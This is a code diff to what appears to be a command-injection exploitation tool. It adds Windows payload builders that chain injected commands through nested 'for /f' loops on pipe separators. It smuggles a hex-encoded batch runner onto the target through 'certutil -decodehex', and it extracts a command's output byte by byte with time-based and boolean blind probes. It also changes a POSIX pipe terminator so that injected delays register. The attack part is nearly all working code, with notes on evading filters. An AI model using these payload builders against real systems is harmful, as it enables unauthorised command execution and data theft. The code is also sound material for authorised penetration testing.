@@ -27,6 +27,7 @@ import random
 import string
 import threading
 import base64
+import binascii
 import importlib
 import gzip
 import zlib
@@ -9018,6 +9019,69 @@ def windows_tail(chain):
   return chain + "rem" + settings.SINGLE_WHITESPACE
 
 """
+The separators a Windows payload can only carry on as a pipe. Started with one of them, a payload
+runs its stages one after another with a pipe as well, never with the '&' the other family uses -
+a payload that reached for it would be blocked wherever only the pipe gets through.
+"""
+WINDOWS_PIPE_FAMILY = ("|", "||")
+
+def windows_pipe_family(chain):
+  return chain in WINDOWS_PIPE_FAMILY
+
+"""
+Run a stage to its end before what follows it, sequenced with nothing but a pipe.
+
+'for /f' runs the command it reads before its own body, and runs that body once per line the
+command printed - so a stage that prints nothing, as a write to a file does, would leave the body
+never run at all. Piped into an 'echo', the stage always hands over exactly one line.
+"""
+def windows_piped_stage(stage, rest):
+  return "for /f %z in ('cmd /c \"" + stage + "|echo .\"') do " + rest
+
+"""
+A batch file that runs a command line once, exactly as it would run typed at a prompt.
+
+Its own first line reads the command from its third and hands it to 'cmd /c' - by then the
+command is the value of a loop variable, which cmd.exe never parses again, so the one parse it
+gets is the child's own. The second line ends the batch before cmd.exe reaches the command itself,
+which a batch would otherwise run under its own rules for '%'.
+"""
+def windows_batch_runner(cmd):
+  return ("@for /f \"usebackq skip=2 tokens=* eol=\" %%x in (\"%~f0\") do @cmd /c %%x" + settings.END_LINE.CRLF +
+          "@exit /b" + settings.END_LINE.CRLF +
+          cmd + settings.END_LINE.CRLF)
+
+"""
+A command run to completion on a Windows target, then what follows it, chained on a pipe alone.
+
+Written into the batch above in hex, through 'certutil -decodehex': on a pipe's right-hand side
+cmd.exe parses the line a second time, taking its carets in the first pass, spacing out a bracketed
+group and dropping an unquoted '=' in the second, so no single escaping of a command survives both.
+Hex digits mean nothing to either pass, and the batch hands the command over once, unparsed. The
+optional output is where the command's own output is written.
+"""
+def windows_piped_chain(chain, cmd, output, stages, last):
+  var = settings.RANDOM_VAR_GENERATOR
+  hex_file = "%temp%\\" + var + ".h"
+  batch_file = "%temp%\\" + var + ".cmd"
+  hexed = binascii.hexlify(windows_batch_runner(cmd).encode(settings.DEFAULT_CODEC)).decode()
+  sequence = (["echo " + hexed + ">" + hex_file,
+               "certutil -f -decodehex " + hex_file + settings.SINGLE_WHITESPACE + batch_file + " >nul",
+               batch_file + (">" + output if output else "")] + list(stages))
+  payload = last
+  for stage in reversed(sequence):
+    payload = windows_piped_stage(stage, payload)
+  return chain + payload + windows_tail(chain)
+
+"""
+A write that has to finish before the probe that reads it, chained in the separator's own family.
+"""
+def windows_write_then(chain, write, probe):
+  if windows_pipe_family(chain):
+    return windows_piped_chain(chain, write, None, [], probe)
+  return chain + write + WINDOWS_CHAIN + probe + WINDOWS_TAIL
+
+"""
 The same, for a POSIX shell: '#' starts a comment, so an unterminated quote or a leftover argument
 after the payload is read as one too, instead of swallowing the payload's own last token.
 """
@@ -9075,10 +9139,6 @@ Read a value off a Windows command and hold the answer back when it stands in th
 ('EQU', 'GEQ', ...) to the expected one.
 """
 def windows_probe(chain, cmd, operator, expected, timesec):
-  # Quoted, so that an operator inside the command stays part of it - but left alone when the
-  # command carries double quotes of its own, which cmd.exe would then pair up with the added ones.
-  if "\"" not in cmd:
-    cmd = "\"" + cmd + "\""
   # The tail matters more here than anywhere else: the delay is asked for by a command that ends in
   # a redirection, and a closing quote the target's own command line carries after it would be read
   # as part of the redirect's filename - which fails, so the delay never happens and the answer
@@ -9086,10 +9146,20 @@ def windows_probe(chain, cmd, operator, expected, timesec):
   # Run through 'cmd /c', or the comparison is lost whenever the payload starts on a pipe: the shell
   # a pipe spawns for its right-hand side has no command extensions, and 'EQU'/'GEQ' are one - the
   # test then never runs, no delay is asked for, and the separator reads as not injectable.
-  return (chain +
-          "for /f \"tokens=* eol=\" %i in ('cmd /c " + cmd + "') do cmd /c if %i " + operator +
+  return chain + windows_probe_body(cmd, operator, expected, timesec) + windows_tail(chain)
+
+"""
+The probe itself, without the separator it starts on or the tail it ends with - for a payload that
+has a stage of its own to run first.
+"""
+def windows_probe_body(cmd, operator, expected, timesec):
+  # Quoted, so that an operator inside the command stays part of it - but left alone when the
+  # command carries double quotes of its own, which cmd.exe would then pair up with the added ones.
+  if "\"" not in cmd:
+    cmd = "\"" + cmd + "\""
+  return ("for /f \"tokens=* eol=\" %i in ('cmd /c " + cmd + "') do cmd /c if %i " + operator +
           settings.SINGLE_WHITESPACE + str(expected) + settings.SINGLE_WHITESPACE +
-          windows_sleep(timesec) + windows_tail(chain))
+          windows_sleep(timesec))
 
 """
 A command's Nth byte (0-based), as the two lowercase hex digits 'certutil -encodehex' writes it -
@@ -9103,17 +9173,24 @@ the bug rather than working around it. Comparable with a plain GEQ/EQU: two fixe
 sort the same way the bytes they stand for do - checked live against every digit/letter boundary
 ('39'/'61', '00'/'ff', ...), not just the one byte this exists for.
 
-Chained as one top-level statement rather than run through 'windows_probe': nesting this chain's
-own 'for /f' a second time inside that one's - which a pipe forces, through 'cmd /c' - stops the
-inner one from running at all, proven live (a bare comparison survives the same nesting; a second
-'for /f' does not, 'usebackq' tried too). Reserved for the unconditional separator this is chained
-with throughout, where nothing forces that extra level.
+Chained with '&' for the separators of that family. A pipe-family separator gets the same stages
+sequenced through nested 'for /f' loops instead (windows_piped_chain()): a nested loop runs once
+per line its command prints, so one fed by a write that prints nothing never runs - which is what
+made nesting look as if it could not work at all.
 """
 def windows_hex_byte_probe(chain, cmd, num_of_chars, operator, expected_hex, timesec):
   var = settings.RANDOM_VAR_GENERATOR
   tmp_file = "%temp%\\" + var + ".tmp"
   hex_file = "%temp%\\" + var + ".hex"
   line, column = divmod(num_of_chars - 1, 16)
+  if windows_pipe_family(chain):
+    # Written with each line's offset in front ('certutil' type 10), so that the line is picked by
+    # comparing that offset: 'skip=' starts at a line but reads every one after it as well.
+    return windows_piped_chain(chain, cmd, tmp_file,
+                               ["certutil -encodehex -f " + tmp_file + settings.SINGLE_WHITESPACE + hex_file + " 10 >nul"],
+                               "for /f \"tokens=1," + str(column + 2) + "\" %b in (" + hex_file + ") do cmd /c if %b EQU " +
+                               format(line * 16, "04x") + " if %c " + operator + settings.SINGLE_WHITESPACE + expected_hex +
+                               settings.SINGLE_WHITESPACE + windows_sleep(timesec))
   offset = column * 3 + (1 if column >= 8 else 0)
   # 'skip=0' is not the no-op its name suggests - cmd.exe's FOR /F silently refuses the whole
   # clause (confirmed live: the loop's own 'do' never runs, not even once, and nothing after it
@@ -9155,12 +9232,17 @@ is a marker on the page and what says no is its absence - read as the difference
 never for what it spells.
 """
 def windows_boolean_probe(chain, cmd, operator, expected):
+  return chain + windows_boolean_body(cmd, operator, expected) + windows_tail(chain)
+
+"""
+The printing probe without the separator it starts on or the tail it ends with.
+"""
+def windows_boolean_body(cmd, operator, expected):
   if "\"" not in cmd:
     cmd = "\"" + cmd + "\""
-  return (chain +
-          "for /f \"tokens=* eol=\" %i in ('cmd /c " + cmd + "') do cmd /c if %i " + operator +
+  return ("for /f \"tokens=* eol=\" %i in ('cmd /c " + cmd + "') do cmd /c if %i " + operator +
           settings.SINGLE_WHITESPACE + str(expected) + settings.SINGLE_WHITESPACE +
-          "echo " + settings.BOOLEAN_MARKER + windows_tail(chain))
+          "echo " + settings.BOOLEAN_MARKER)
 
 """
 Report whether an interaction carries the result of the sum the payload asked the target to work
@@ -9219,6 +9301,14 @@ def terminate_payload(payload, separator, keep_output=False):
   right: the remainder usually provides it, but where the payload is the last thing in the value
   there is nothing to provide, and the shell is handed an unfinished line. A ":" closes those -
   it does nothing, and reads whatever follows as arguments it ignores.
+
+  Not after a pipe. A shell is only required to wait for the last command of a pipeline, and ksh
+  waits for nothing else: with ":" last, it returns while the commands before it are still
+  running, so a delay is never seen and a request goes out after the answer. 'cat' reads the pipe
+  to its end and so outlasts every command feeding it. Whatever follows lands on the ':' behind
+  '||', which 'cat' never reaches - a 'cat' handed it as arguments would open them as files and
+  stop reading the pipe at all. No space and no '-', so nothing a payload sent through a filter on
+  either has to carry is added.
   """
   # Nothing to terminate: a separator this technique has no payload for is left empty, and the
   # callers read that emptiness as "not supported" - a lone separator would read as a payload.
@@ -9230,6 +9320,8 @@ def terminate_payload(payload, separator, keep_output=False):
   # result out of the response needs that output to reach the response instead.
   if keep_output and separator == settings.PIPE_SEPARATOR:
     return payload
+  if separator == settings.PIPE_SEPARATOR:
+    return payload + separator + settings.PIPE_DRAIN
   return payload + separator + (settings.NO_OPERATION if separator in settings.BINARY_SEPARATORS else "")
 
 # Whether the place under test is an HTTP header other than the cookie, whose value nothing URL-decodes.
